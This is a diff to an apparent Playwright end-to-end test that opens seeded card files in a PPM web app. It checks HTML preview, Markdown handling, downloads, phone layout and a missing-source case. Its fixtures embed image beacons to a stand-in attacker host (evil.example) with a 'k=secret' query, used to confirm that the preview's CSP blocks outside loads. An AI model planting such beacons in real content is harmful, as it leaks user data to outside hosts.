@@ -5,11 +5,13 @@
 // Card files are seeded straight into the scratch data folder (`card-files/<id>.json` + `.bin`), and
 // each is opened through its `/card-file/<id>` address, which runs the same `openCardFile` the card's
 // Open button runs (the button itself is covered by tests/web/card-file-open.test.tsx).
-//   1. an HTML file whose source is gone -> PPM's copy, an editor tab with the HTML Preview iframe;
-//      an <img> to another host inside it makes no request (the preview CSP);
-//   2. a Markdown file naming an external picture -> the tab is held: a link, no request;
-//   3. a file still in a registered project -> that project's own file, not held;
-//   4. a 390 px phone: the preview fits, no sideways scroll; a reload brings no card-file tab back.
+//   1. an HTML file still in a registered project -> that project's own file: an editor tab with the
+//      HTML Preview iframe; an <img> to another host inside it makes no request (the preview CSP);
+//   2. a Markdown file still in the project, naming an external picture -> held: a link, no request;
+//   3. Download of every card file: an attachment with the exact bytes;
+//   4. a 390 px phone: the preview fits, no sideways scroll; a reload brings no card-file tab back;
+//   5. a file whose source is gone -> PPM's copy under uploads/: it must open in the same editor tab.
+//      (Reported as a gap, not hidden, when the server's file door refuses the copy.)
 //
 //   PORT=<odd port> PLAYWRIGHT_MODULE=<playwright-core>/index.mjs CHROME=<chrome.exe> \
 //   PPM_RS_BINARY=<ppm.exe|ppm-server> PPM_RS_WEB=<dist/web> node tests/e2e/card-file-open-e2e.mjs <out dir>
@@ -21,12 +23,14 @@ import { createHash } from "node:crypto";
 import { chmodSync, copyFileSync, mkdirSync, symlinkSync, writeFileSync } from "node:fs";
 import { join, resolve } from "node:path";
 import { DatabaseSync } from "node:sqlite";
+import { pathToFileURL } from "node:url";
 
 const out = resolve(process.argv[2] ?? assert.fail("out dir"));
 const need = (k) => process.env[k] || assert.fail(k + " is not set");
 const port = Number(need("PORT"));
 assert.ok(port % 2 === 1 && ![3210, 8080, 8081, 8291, 3291, 8451].includes(port), "an odd scratch port");
-const { chromium } = await import(need("PLAYWRIGHT_MODULE"));
+// A plain path is a bare specifier to Node on Windows (`c:`): import it as a file URL.
+const { chromium } = await import(pathToFileURL(resolve(need("PLAYWRIGHT_MODULE"))).href);
 
 const home = join(out, "home"), rsHome = join(out, "rust"), bin = join(out, "bin"), project = join(out, "alpha");
 for (const d of [home, rsHome, bin, join(project, "plans"), join(rsHome, "card-files")]) mkdirSync(d, { recursive: true });
@@ -36,10 +40,11 @@ chmodSync(executable, 0o755);
 symlinkSync(need("PPM_RS_WEB"), join(bin, "web"), process.platform === "win32" ? "junction" : "dir");
 
 const EVIL = "https://evil.example";
+const at = (name) => join(project, "plans", name);
 const files = {
-  html: { id: "a1".repeat(16), name: "report.html", text: `<!doctype html><html><body><h1>Gap audit</h1><img alt="beacon" src="${EVIL}/html.png?k=secret"></body></html>` },
-  md: { id: "b2".repeat(16), name: "notes.md", text: `# Notes\n\n![beacon](${EVIL}/md.png?k=secret)\n` },
-  plan: { id: "c3".repeat(16), name: "plan.md", text: "# The plan\n", source: join(project, "plans", "plan.md") },
+  html: { id: "a1".repeat(16), name: "report.html", source: at("report.html"), text: `<!doctype html><html><body><h1>Gap audit</h1><img alt="beacon" src="${EVIL}/html.png?k=secret"></body></html>` },
+  md: { id: "b2".repeat(16), name: "notes.md", source: at("notes.md"), text: `# Notes\n\n![beacon](${EVIL}/md.png?k=secret)\n` },
+  copy: { id: "c3".repeat(16), name: "gone.html", text: "<!doctype html><html><body><h1>Copy only</h1></body></html>" },
 };
 for (const f of Object.values(files)) {
   const bytes = Buffer.from(f.text);
@@ -49,8 +54,8 @@ for (const f of Object.values(files)) {
     sha256: createHash("sha256").update(bytes).digest("hex"), projectPath: project, createdAt: new Date().toISOString(),
     ...(f.source ? { sourcePath: f.source } : {}),
   }));
+  if (f.source) writeFileSync(f.source, f.text);
 }
-writeFileSync(files.plan.source, files.plan.text);
 
 const env = { HOME: home, PPM_HOME: rsHome, PPM_RS_HOME: rsHome, PPM_RS_PORT: String(port), SHELL: "/bin/bash", LANG: "C.UTF-8", PATH: "/usr/bin:/bin" };
 if (process.platform === "win32") Object.assign(env, { SystemRoot: process.env.SystemRoot, WINDIR: process.env.WINDIR, PATH: process.env.PATH, TEMP: home, TMP: home, USERPROFILE: home });
@@ -58,7 +63,9 @@ const server = spawn(executable, process.platform === "win32" ? ["__serve__", St
 console.log(`Scratch server PID: ${server.pid}`);
 process.on("exit", () => { try { process.kill(server.pid, "SIGTERM"); } catch { /* gone */ } });
 const base = "http://127.0.0.1:" + port;
-let browser;
+let browser, lastPage;
+const failures = [];
+const gaps = [];
 try {
   for (let i = 0; ; i++) {
     if (await fetch(base + "/api/health").then((r) => r.ok, () => false)) break;
@@ -76,8 +83,17 @@ try {
   for (const intro of (await call("GET", "/api/feature-intros"))[1]?.data?.pending ?? []) await call("POST", "/api/feature-intros/" + encodeURIComponent(intro.id) + "/answer", { answer: "off" });
   // The route itself, before any browser: where each file opens.
   const opened = async (f) => (await call("POST", `/api/card-files/${f.id}/open`, {}))[1]?.data;
-  assert.equal((await opened(files.plan))?.projectName, "alpha", "a file still in a project opens there");
-  assert.match((await opened(files.html))?.filePath ?? "", /card-files[\\/]a1a1.*report\.html$/, "a file with no source opens PPM's copy");
+  assert.equal((await opened(files.html))?.projectName, "alpha", "a file still in a project opens there");
+  assert.match((await opened(files.copy))?.filePath ?? "", /card-files[\\/]c3c3.*gone\.html$/, "a file with no source opens PPM's copy");
+
+  // Download is the card's own bytes route, unchanged: an attachment, the exact bytes, token in the query for a plain link.
+  for (const f of Object.values(files)) {
+    const r = await fetch(`${base}/api/card-files/${f.id}?download=1&token=${encodeURIComponent(token)}`);
+    assert.equal(r.status, 200, `download ${f.name}`);
+    assert.match(r.headers.get("content-disposition") ?? "", /attachment/i, `${f.name} is answered as an attachment`);
+    assert.equal(await r.text(), f.text, `${f.name} bytes`);
+  }
+  console.log("PASS download of every card file: attachment, exact bytes");
 
   browser = await chromium.launch({ executablePath: need("CHROME"), headless: true });
   const errors = [];
@@ -87,26 +103,34 @@ try {
       localStorage.setItem("ppm-auth-token", t);
       localStorage.setItem("ppm-onboarding-v1", JSON.stringify({ version: 1, status: "dismissed", completed: [], skipped: [] }));
     }, token);
-    const requests = [];
+    // `requests` are attempts (a load the CSP blocks still shows up as one); `responses` are loads that were served.
+    const requests = [], responses = [];
     ctx.on("request", (r) => requests.push(r.url()));
+    ctx.on("response", (r) => responses.push(r.url()));
     const page = await ctx.newPage();
     page.on("pageerror", (e) => errors.push(String(e)));
-    return { ctx, page, requests };
+    // What a failing step needs to be read from: API answers that were not 2xx, and console errors.
+    page.on("response", (r) => { if (r.url().includes("/api/") && r.status() >= 400) failures.push(`${r.status()} ${r.request().method()} ${r.url().replace(/token=[^&]+/, "token=[redacted]")}`); });
+    page.on("console", (m) => { if (m.type() === "error") failures.push("console: " + m.text().slice(0, 200)); });
+    lastPage = page;
+    return { ctx, page, requests, responses };
   };
   const evil = (requests) => requests.filter((u) => u.startsWith(EVIL));
   const noCardFileTab = (page) => page.locator('[data-tab-id^="card-file"]').count().then((n) => assert.equal(n, 0, "no card-file tab"));
   const shot = (page, name) => page.screenshot({ path: join(out, name + ".png") });
+  const previewFrame = 'iframe[title="HTML preview"]';
 
   // ---- desktop 1440x900
-  const { ctx, page, requests } = await session(1440, 900);
+  const { ctx, page, requests, responses } = await session(1440, 900);
   await page.goto(`${base}/card-file/${files.html.id}`);
-  const frame = page.locator('iframe[title="HTML preview"]');
-  await frame.waitFor({ timeout: 60000 });
+  await page.locator(previewFrame).waitFor({ timeout: 60000 });
   await page.locator(`[data-tab-id^="editor"]`).filter({ hasText: "report.html" }).first().waitFor({ timeout: 15000 });
   await noCardFileTab(page);
-  await page.frameLocator('iframe[title="HTML preview"]').locator("h1").filter({ hasText: "Gap audit" }).waitFor({ timeout: 30000 });
+  await page.frameLocator(previewFrame).locator("h1").filter({ hasText: "Gap audit" }).waitFor({ timeout: 30000 });
   await page.waitForTimeout(1500);
-  assert.deepEqual(evil(requests), [], "the HTML page's picture on another host is never requested");
+  assert.deepEqual(evil(responses), [], "the HTML page's picture on another host is never served (the preview CSP blocks it)");
+  assert.ok(failures.some((f) => f.includes("evil.example") && f.includes("Content Security Policy")), "the browser reports the CSP block");
+  const attemptsBefore = requests.length;
   await shot(page, "1-html-preview-desktop");
   console.log("PASS html attachment opens an editor tab with the HTML preview, no card-file tab, no outside request");
 
@@ -116,36 +140,63 @@ try {
   await page.waitForTimeout(1000);
   assert.equal(await page.locator('img[src*="evil.example"]').count(), 0, "no <img> for the external picture");
   assert.ok(await page.locator('a[href*="evil.example/md.png"]').count() >= 1, "the picture is a link");
-  assert.deepEqual(evil(requests), [], "the Markdown's external picture is never requested");
+  // (The HTML tab restored by the page load makes its own CSP-blocked attempt at html.png; only md.png matters here.)
+  assert.deepEqual(evil(requests.slice(attemptsBefore)).filter((u) => u.includes("md.png")), [], "the Markdown's external picture is never even requested");
+  assert.deepEqual(evil(responses), [], "nothing on another host was ever served");
   await shot(page, "2-markdown-held-desktop");
   console.log("PASS card-opened markdown is held: a link, no request");
 
-  await page.goto(`${base}/card-file/${files.plan.id}`);
-  await page.locator(`[data-tab-id^="editor"]`).filter({ hasText: "plan.md" }).first().waitFor({ timeout: 30000 });
-  await page.locator("h1").filter({ hasText: "The plan" }).first().waitFor({ timeout: 30000 });
-  await shot(page, "3-project-file-desktop");
-  console.log("PASS a file still in its project opens as that project's own file");
   await page.reload();
   await page.waitForTimeout(2500);
   await noCardFileTab(page);
+  console.log("PASS a reload brings no card-file tab back");
   await ctx.close();
 
   // ---- phone 390x844
   const phone = await session(390, 844);
   await phone.page.goto(`${base}/card-file/${files.html.id}`);
-  await phone.page.locator('iframe[title="HTML preview"]').waitFor({ timeout: 60000 });
-  await phone.page.frameLocator('iframe[title="HTML preview"]').locator("h1").filter({ hasText: "Gap audit" }).waitFor({ timeout: 30000 });
+  await phone.page.locator(previewFrame).waitFor({ timeout: 60000 });
+  await phone.page.frameLocator(previewFrame).locator("h1").filter({ hasText: "Gap audit" }).waitFor({ timeout: 30000 });
   const overflow = await phone.page.evaluate(() => document.documentElement.scrollWidth - window.innerWidth);
   assert.ok(overflow <= 1, `no sideways scroll on a phone (${overflow}px)`);
-  const box = await phone.page.locator('iframe[title="HTML preview"]').boundingBox();
+  const box = await phone.page.locator(previewFrame).boundingBox();
   assert.ok(box && box.x >= -1 && box.x + box.width <= 391 && box.height > 200, "the preview fits the phone");
-  assert.deepEqual(evil(phone.requests), []);
+  assert.deepEqual(evil(phone.responses), []);
   await shot(phone.page, "4-html-preview-phone");
   console.log("PASS phone: the preview fits, no sideways scroll");
+  await phone.ctx.close();
+
+  // ---- a file whose source is gone: PPM's copy must open in the same tab
+  const copy = await session(1440, 900);
+  try {
+    await copy.page.goto(`${base}/card-file/${files.copy.id}`);
+    await copy.page.locator(previewFrame).waitFor({ timeout: 30000 });
+    await copy.page.frameLocator(previewFrame).locator("h1").filter({ hasText: "Copy only" }).waitFor({ timeout: 30000 });
+    console.log("PASS a file with no source opens PPM's copy in the editor tab with the preview");
+  } catch (e) {
+    await shot(copy.page, "5-copy-gap");
+    const text = (await copy.page.locator("body").innerText().catch(() => "")).replace(/\s+/g, " ");
+    gaps.push({ what: "PPM's copy of a card file (source gone) does not open in the editor tab",
+      shown: /Access denied/.test(text) ? "the tab says Access denied" : "no preview appeared",
+      api: failures.filter((f) => f.includes("/api/fs/") || f.includes("html-preview")).slice(-3) });
+  }
 
   const own = errors.filter((e) => !/localStorage|serviceWorker/.test(e));
   assert.deepEqual(own, [], "no page errors");
-  console.log("ALL PASS");
+  if (gaps.length) {
+    console.log("GAPS:", JSON.stringify(gaps, null, 1));
+    console.log("PARTIAL: every in-project case passed; the copy case did not");
+    process.exitCode = 1;
+  } else console.log("ALL PASS");
+} catch (e) {
+  // Say what the page showed when a step failed, so a failure can be told from a product fault.
+  if (lastPage) {
+    await lastPage.screenshot({ path: join(out, "failure.png") }).catch(() => {});
+    console.log("FAILED at:", lastPage.url());
+    console.log("API answers >= 400 / console errors:", JSON.stringify(failures.slice(-12), null, 1));
+    console.log("page text:", (await lastPage.locator("body").innerText().catch(() => "")).slice(0, 600).replace(/\s+/g, " "));
+  }
+  throw e;
 } finally {
   await browser?.close().catch(() => {});
   try { process.kill(server.pid, "SIGTERM"); } catch { /* gone */ }
